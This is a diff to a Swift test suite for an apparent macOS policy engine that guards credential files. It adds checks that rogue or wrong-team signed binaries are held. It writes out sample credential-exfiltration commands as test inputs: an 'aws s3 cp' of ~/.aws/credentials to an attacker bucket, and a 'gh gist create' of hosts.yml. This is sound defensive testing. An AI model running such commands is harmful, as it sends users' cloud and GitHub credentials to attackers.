@@ -269,12 +269,30 @@ final class PolicyEngineTests: XCTestCase {
             pid: 3200,
             executablePath: "/opt/homebrew/bin/aws",
             processName: "aws",
-            codeSignature: CodeSignatureSummary(isSigned: true, isValid: true, bundleID: "aws", teamID: "AMZNTEAM01")
+            codeSignature: CodeSignatureSummary(isSigned: true, isValid: true, bundleID: "aws", teamID: "94KV3E626L")
         )
         XCTAssertEqual(
             engine.evaluateFileAccess(actor: awsClient, touchedPath: "\(home)/.aws/credentials", vaults: vaults, rules: [], homeDirectory: home)?.verdict,
             .allowed
         )
+
+        // Rogue Developer-ID-signed binary named `aws` or `ssh` in user-writable `/opt/homebrew/bin` MUST NOT get automatic owner trust (CWE-863)
+        for (roguePath, rogueName, targetFile) in [
+            ("/opt/homebrew/bin/aws", "aws", "\(home)/.aws/credentials"),
+            ("/opt/homebrew/bin/ssh", "ssh", "\(home)/.ssh/id_ed25519")
+        ] {
+            let rogueSignedCLI = ProcessInfoRecord(
+                pid: 3201,
+                executablePath: roguePath,
+                processName: rogueName,
+                codeSignature: CodeSignatureSummary(isSigned: true, isValid: true, isAdHoc: false, bundleID: rogueName, teamID: "ATTACKER99", cdHash: "deadbeef")
+            )
+            XCTAssertEqual(
+                engine.evaluateFileAccess(actor: rogueSignedCLI, touchedPath: targetFile, vaults: vaults, rules: [], homeDirectory: home)?.verdict,
+                .held,
+                "Third-party Developer ID binary '\(rogueName)' signed by unrelated team in /opt/homebrew/bin must require explicit approval"
+            )
+        }
 
         let azureClient = ProcessInfoRecord(
             pid: 3300,
@@ -1086,7 +1104,13 @@ final class PolicyEngineTests: XCTestCase {
                 signingAuthority: "Apple Signed System Volume (com.apple.cfprefsd)"
             )
         )
-        XCTAssertFalse(ProcessInterceptor.shared.isSafeToSignal(pid: 973, processName: "cfprefsd"))
+        XCTAssertFalse(
+            ProcessInterceptor.shared.isSafeToSignal(
+                pid: 973,
+                processName: "cfprefsd",
+                executablePath: "/usr/sbin/cfprefsd"
+            )
+        )
         XCTAssertEqual(
             engine.evaluateFileAccess(
                 actor: cfprefsd,
@@ -1279,9 +1303,15 @@ final class PolicyEngineTests: XCTestCase {
             executablePath: agentPath,
             processName: "gpg-agent",
             arguments: [agentPath, "--daemon", "--enable-ssh"],
-            codeSignature: CodeSignatureSummary(isSigned: true, isValid: true, teamID: "TESTTEAM01")
+            codeSignature: CodeSignatureSummary(isSigned: true, isValid: true, teamID: "PKV8ZPD836")
         )
-        XCTAssertFalse(ProcessInterceptor.shared.isSafeToSignal(pid: 32370, processName: "gpg-agent"))
+        XCTAssertFalse(
+            ProcessInterceptor.shared.isSafeToSignal(
+                pid: 32370,
+                processName: "ssh-agent",
+                executablePath: "/usr/bin/ssh-agent"
+            )
+        )
         XCTAssertEqual(
             engine.evaluateFileAccess(actor: sshAuthgate, touchedPath: gpgSSHSock, operation: "connects", vaults: vaults, rules: [], homeDirectory: home)?.verdict,
             .allowed
@@ -1466,12 +1496,18 @@ final class PolicyEngineTests: XCTestCase {
             engine.evaluateFileAccess(actor: replacedKubectl, touchedPath: "\(home)/.kube/config", vaults: vaults, rules: [pinnedApproval], homeDirectory: home)?.verdict,
             .held
         )
-        // A vendor Team-signed CLI in the same prefix is trusted by signature
+        // A vendor Team-signed CLI in the same prefix is trusted ONLY when its Team ID matches the bound vendor (Google LLC EQHXZ8M8AV)
         var teamSignedKubectl = homebrewKubectl
-        teamSignedKubectl.codeSignature = CodeSignatureSummary(isSigned: true, isValid: true, bundleID: "kubectl", teamID: "K8STEAM001")
+        teamSignedKubectl.codeSignature = CodeSignatureSummary(isSigned: true, isValid: true, bundleID: "kubectl", teamID: "EQHXZ8M8AV")
         XCTAssertEqual(
             engine.evaluateFileAccess(actor: teamSignedKubectl, touchedPath: "\(home)/.kube/config", vaults: vaults, rules: [], homeDirectory: home)?.verdict,
             .allowed
+        )
+        var wrongTeamKubectl = homebrewKubectl
+        wrongTeamKubectl.codeSignature = CodeSignatureSummary(isSigned: true, isValid: true, bundleID: "kubectl", teamID: "UNRELATED1")
+        XCTAssertEqual(
+            engine.evaluateFileAccess(actor: wrongTeamKubectl, touchedPath: "\(home)/.kube/config", vaults: vaults, rules: [], homeDirectory: home)?.verdict,
+            .held
         )
         XCTAssertEqual(
             engine.evaluateFileAccess(actor: teamSignedKubectl, touchedPath: "\(home)/.config/gcloud/credentials.db", vaults: vaults, rules: [], homeDirectory: home)?.verdict,
@@ -1731,9 +1767,9 @@ final class PolicyEngineTests: XCTestCase {
 
         // aws: listing is fine, uploading the credentials file to S3 is not
         let creds = "\(home)/.aws/credentials"
-        let awsLs = ownerActor("/usr/local/bin/aws", ["aws", "--profile", "prod", "s3", "ls"], apple: false, team: "AMZNTEAM01")
+        let awsLs = ownerActor("/usr/local/bin/aws", ["aws", "--profile", "prod", "s3", "ls"], apple: false, team: "94KV3E626L")
         XCTAssertNil(PolicyEngine.ownerToolTransferReason(processName: "aws", arguments: awsLs.arguments, matchedPath: creds, homeDirectory: home))
-        let awsUpload = ownerActor("/usr/local/bin/aws", ["aws", "s3", "cp", "~/.aws/credentials", "s3://attacker-bucket/c"], apple: false, team: "AMZNTEAM01")
+        let awsUpload = ownerActor("/usr/local/bin/aws", ["aws", "s3", "cp", "~/.aws/credentials", "s3://attacker-bucket/c"], apple: false, team: "94KV3E626L")
         XCTAssertEqual(payloadVerdict(awsUpload, path: creds, raw: "~/.aws/credentials")?.verdict, .held)
         XCTAssertNotNil(PolicyEngine.ownerToolTransferReason(
             processName: "aws",
@@ -1744,7 +1780,7 @@ final class PolicyEngineTests: XCTestCase {
 
         // gh: explicit hosts.yml argument is an upload attempt
         let hosts = "\(home)/.config/gh/hosts.yml"
-        let ghGist = ownerActor("/opt/homebrew/bin/gh", ["gh", "gist", "create", "~/.config/gh/hosts.yml"], apple: false, team: "GHTEAM0001")
+        let ghGist = ownerActor("/opt/homebrew/bin/gh", ["gh", "gist", "create", "~/.config/gh/hosts.yml"], apple: false, team: "VEKTX9H2N7")
         XCTAssertEqual(payloadVerdict(ghGist, path: hosts, raw: "~/.config/gh/hosts.yml")?.threatKind, .heuristicDataLeak)
 
         // kubectl: --kubeconfig is normal usage, kubectl cp into a pod is a transfer
